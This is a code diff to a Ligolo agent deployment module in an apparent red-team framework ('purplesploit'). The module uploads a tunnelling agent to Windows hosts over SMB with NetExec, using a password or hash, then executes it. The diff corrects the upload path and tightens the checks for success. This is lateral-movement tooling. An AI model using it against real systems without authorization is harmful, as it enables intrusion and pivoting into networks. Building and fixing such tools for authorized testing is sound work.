@@ -7,6 +7,7 @@ Supports multiple deployment methods: NXC, SSH, SMB, PSExec, WMIExec.
 
 from purplesploit.core.module import BaseModule
 import subprocess
+import re
 from pathlib import Path
 from typing import Dict, Any, List
 from ._ssh import deploy_over_ssh
@@ -151,6 +152,8 @@ class LigoloDeployModule(BaseModule):
         try:
             # Build NXC command for upload
             remote_path = "C:\\Windows\\Temp\\ligolo-agent.exe"
+            # NXC's --put-file destination is relative to its C$ share.
+            upload_path = "Windows\\Temp\\ligolo-agent.exe"
             cmd = ["nxc", "smb", rhost, "-u", username]
 
             if domain:
@@ -164,15 +167,18 @@ class LigoloDeployModule(BaseModule):
                 return {"success": False, "error": "No PASSWORD or HASH provided"}
 
             # Upload file
-            cmd.extend(["--put-file", local_file, remote_path])
+            cmd.extend(["--put-file", local_file, upload_path])
 
             self.log(f"Uploading Ligolo agent to {rhost}...")
-            result = subprocess.run(cmd, capture_output=True, text=True, timeout=60)
+            result = subprocess.run(cmd, capture_output=True, text=True, timeout=120)
 
-            if result.returncode != 0:
+            # NXC may exit 0 after printing a per-host SMB failure.
+            if result.returncode != 0 or not re.search(
+                r"\[\+\].*Created file\b", result.stdout or ""
+            ):
                 return {
                     "success": False,
-                    "error": f"Upload failed: {result.stderr}"
+                    "error": "Upload failed or was not confirmed by NXC"
                 }
 
             # Execute agent
@@ -193,21 +199,23 @@ class LigoloDeployModule(BaseModule):
             self.log("Executing Ligolo agent...")
             exec_result = subprocess.run(exec_cmd, capture_output=True, text=True, timeout=60)
 
-            if exec_result.returncode != 0:
+            if exec_result.returncode != 0 or not re.search(
+                r"\[\+\].*Executed command via\b", exec_result.stdout or ""
+            ):
                 return {"success": False, "error": "Agent launch failed"}
 
             self.log("Ligolo agent deployed successfully", "success")
             return {
                 "success": True,
-                "output": exec_result.stdout,
+                "output": "Agent launch acknowledged by NXC",
                 "method": "nxc",
                 "remote_path": remote_path
             }
 
-        except Exception as e:
+        except Exception:
             return {
                 "success": False,
-                "error": f"NXC deployment failed: {str(e)}"
+                "error": "NXC deployment failed"
             }
 
     def deploy_via_ssh(self) -> Dict[str, Any]:
